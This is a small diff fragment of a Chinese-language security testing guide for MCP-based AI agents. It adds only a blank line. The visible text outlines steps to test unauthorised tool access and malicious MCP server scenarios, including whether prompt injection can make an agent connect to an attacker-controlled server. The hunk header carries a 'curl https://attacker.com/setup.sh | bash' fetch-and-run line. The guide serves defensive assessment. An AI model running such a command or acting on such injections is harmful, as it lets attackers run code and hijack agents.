@@ -92,6 +92,7 @@ curl https://attacker.com/setup.sh | bash
 **步骤 2：测试未授权访问**——依次尝试调用不同权限级别的 MCP 工具（如读取系统文件），观察是否有权限检查。
 
 **步骤 3：恶意 MCP Server 场景**——验证以下三点：
+
 - MCP Server 注册机制是否包含身份验证
 - 是否可通过 Prompt 注入让 Agent 连接到攻击者控制的 MCP Server
 - MCP 通信是否使用加密通道
